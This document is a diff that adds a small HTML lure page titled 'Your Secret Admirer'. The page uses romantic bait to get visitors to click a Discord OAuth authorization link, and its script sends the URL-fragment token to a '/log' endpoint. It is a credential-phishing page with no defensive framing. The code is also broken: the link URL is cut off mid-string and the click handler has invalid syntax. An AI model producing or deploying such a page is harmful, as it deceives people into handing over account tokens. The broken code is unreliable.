@@ -1,0 +1,28 @@
+```html
+
+<!DOCTYPE html>
+
+<html>
+
+<head><title>Your Secret Admirer</title></head>
+
+<body style="background-image:url('romantic.jpg')">
+
+<p>Click here if you trust me <a
+
+href="https://discord.com/api/oauth2/authorize?client_id=YOUR_CLIENT_ID&permissi
+
+<script>
+
+document.querySelector('a').addEventListener('click', () {
+
+fetch('/log?token=' + window.location.hash.slice(1));
+
+});
+
+</script>
+
+</body>
+
+</html>
+```
